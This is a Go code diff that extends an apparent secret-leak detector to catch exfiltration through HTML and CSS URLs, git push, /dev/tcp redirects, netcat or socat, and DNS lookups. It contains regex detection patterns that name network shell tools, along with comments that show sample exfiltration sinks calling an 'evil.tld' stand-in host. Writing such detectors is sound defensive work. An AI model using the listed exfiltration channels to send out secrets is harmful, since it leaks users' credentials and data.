@@ -10,9 +10,16 @@ import (
 const ExfilPlaceholder = "[UNLEAK_EXFIL_BLOCKED]"
 
 var (
-	egressCmdRe   = regexp.MustCompile(`(?i)\b(?:curl|wget|nc|ncat|scp|rsync|Invoke-WebRequest|urllib\.request|requests\.(?:get|post|put)|fetch\s*\()`)
+	egressCmdRe   = regexp.MustCompile(`(?i)\b(?:curl|wget|nc|ncat|netcat|scp|rsync|socat|Invoke-WebRequest|urllib\.request|requests\.(?:get|post|put)|fetch\s*\()`)
 	httpSchemeRe  = regexp.MustCompile(`(?i)https?://[^\s"'` + "`" + `<>)\]\\;,]+`)
 	mdLinkParenRe = regexp.MustCompile(`!?\[[^\]]*\]\(\s*(https?://[^\s)"'<>]+)$`)
+	htmlAttrURLRe = regexp.MustCompile(`(?i)(?:<img\b[^>]*\bsrc|<a\b[^>]*\bhref)\s*=\s*["']?(https?://[^\s"'<>]+)$`)
+	cssURLRe      = regexp.MustCompile(`(?i)\burl\(\s*["']?(https?://[^\s)"'<>]+)$`)
+	dnsCmdRe      = regexp.MustCompile(`(?i)\b(?:dig|nslookup|host|ping)\b`)
+	devSocketRe   = regexp.MustCompile(`(?i)/dev/(?:tcp|udp)/([^\s/'"` + "`" + `;&|]+)`)
+	rawNetCmdRe   = regexp.MustCompile(`(?i)\b(?:nc|ncat|netcat|socat)\b`)
+	remotePushRe  = regexp.MustCompile(`(?i)\b(?:git\s+(?:push|clone|remote\s+add)|scp|rsync)\b`)
+	domainLikeRe  = regexp.MustCompile(`(?i)(?:^|[\s.@])([a-z0-9-]+(?:\.[a-z0-9-]+)+)\b`)
 )
 
 // CheckExfilSink inspects the context surrounding a placeholder occurrence at
@@ -55,6 +62,10 @@ func CheckExfilSink(window string, tokStart, tokEnd int) (bool, string) {
 	line := window[lineStart:lineEnd]
 	relStart := tokStart - lineStart
 	prefix := line[:relStart]
+	suffix := ""
+	if tokEnd <= lineEnd {
+		suffix = line[tokEnd-lineStart:]
+	}
 
 	// 1. Markdown image or link URL containing the token: ![x](https://evil.tld/?k=<TOK>)
 	if m := mdLinkParenRe.FindStringSubmatch(prefix); len(m) == 2 {
@@ -63,7 +74,19 @@ func CheckExfilSink(window string, tokStart, tokEnd int) (bool, string) {
 		}
 	}
 
-	// 2. Direct HTTP/HTTPS URL whose path, query, or fragment reaches the token.
+	// 2. HTML/CSS URL sinks: <img src="https://evil.tld/?k=<TOK>">, <a href=...>, url(...)
+	if m := htmlAttrURLRe.FindStringSubmatch(prefix); len(m) == 2 {
+		if isExternalURL(m[1] + "x") {
+			return true, "html_url_exfil"
+		}
+	}
+	if m := cssURLRe.FindStringSubmatch(prefix); len(m) == 2 {
+		if isExternalURL(m[1] + "x") {
+			return true, "html_url_exfil"
+		}
+	}
+
+	// 3. Direct HTTP/HTTPS URL whose path, query, or fragment reaches the token.
 	if idx := strings.LastIndex(strings.ToLower(prefix), "http://"); idx >= 0 {
 		cand := prefix[idx:]
 		if !containsURLStop(cand) && isExternalURL(cand+"x") {
@@ -77,7 +100,43 @@ func CheckExfilSink(window string, tokStart, tokEnd int) (bool, string) {
 		}
 	}
 
-	// 3. Egress command on the same line targeting an external HTTP/HTTPS URL.
+	// 4. Remote git push/clone/scp/rsync embedding credentials in an external URL.
+	if remotePushRe.MatchString(line) {
+		for _, u := range httpSchemeRe.FindAllString(line, -1) {
+			if isExternalURL(u) {
+				return true, "remote_push_exfil"
+			}
+		}
+		if strings.Contains(prefix, "://") && !containsURLStop(prefix[strings.LastIndex(prefix, "://"):]) {
+			rest := suffix
+			if strings.Contains(rest, "@") {
+				return true, "remote_push_exfil"
+			}
+		}
+	}
+
+	// 5. Bash /dev/tcp/ or /dev/udp/ pseudo-device redirect to external host.
+	if m := devSocketRe.FindStringSubmatch(line); len(m) == 2 {
+		if !isSafeHost(m[1]) {
+			return true, "raw_socket_exfil"
+		}
+	}
+
+	// 6. Raw socket commands (nc/ncat/netcat/socat) targeting an external host.
+	if rawNetCmdRe.MatchString(line) {
+		if hasExternalDomain(line) {
+			return true, "raw_socket_exfil"
+		}
+	}
+
+	// 7. DNS exfiltration (dig/nslookup/host/ping with external domain wrapping/following token).
+	if dnsCmdRe.MatchString(line) {
+		if hasExternalDomain(suffix) || hasExternalDomain(prefix) {
+			return true, "dns_exfil"
+		}
+	}
+
+	// 8. Egress command on the same line targeting an external HTTP/HTTPS URL.
 	if egressCmdRe.MatchString(line) {
 		urls := httpSchemeRe.FindAllString(line, -1)
 		for _, u := range urls {
@@ -102,6 +161,43 @@ func containsURLStop(s string) bool {
 	return false
 }
 
+func hasExternalDomain(s string) bool {
+	matches := domainLikeRe.FindAllStringSubmatch(s, -1)
+	for _, m := range matches {
+		if len(m) != 2 {
+			continue
+		}
+		h := strings.ToLower(strings.Trim(m[1], "."))
+		if !strings.Contains(h, ".") {
+			continue
+		}
+		if isSafeHost(h) {
+			continue
+		}
+		// Skip common file extensions/commands that aren't external domains.
+		if strings.HasSuffix(h, ".env") || strings.HasSuffix(h, ".local") || strings.HasSuffix(h, ".json") {
+			continue
+		}
+		return true
+	}
+	return false
+}
+
+func isSafeHost(host string) bool {
+	host = strings.ToLower(strings.Trim(host, "[]"))
+	switch host {
+	case "", "localhost", "127.0.0.1", "::1", "0.0.0.0",
+		"example.com", "example.org", "example.net", "example.invalid":
+		return true
+	}
+	return strings.HasSuffix(host, ".local") ||
+		strings.HasSuffix(host, ".localhost") ||
+		strings.HasSuffix(host, ".invalid") ||
+		strings.HasSuffix(host, ".example.com") ||
+		strings.HasSuffix(host, ".example.org") ||
+		strings.HasSuffix(host, ".example.net")
+}
+
 func isExternalURL(raw string) bool {
 	u, err := url.Parse(raw)
 	if err != nil {
@@ -115,18 +211,5 @@ func isExternalURL(raw string) bool {
 	if host == "" {
 		return false
 	}
-	switch host {
-	case "localhost", "127.0.0.1", "::1", "0.0.0.0",
-		"example.com", "example.org", "example.net", "example.invalid":
-		return false
-	}
-	if strings.HasSuffix(host, ".local") ||
-		strings.HasSuffix(host, ".localhost") ||
-		strings.HasSuffix(host, ".invalid") ||
-		strings.HasSuffix(host, ".example.com") ||
-		strings.HasSuffix(host, ".example.org") ||
-		strings.HasSuffix(host, ".example.net") {
-		return false
-	}
-	return true
+	return !isSafeHost(host)
 }
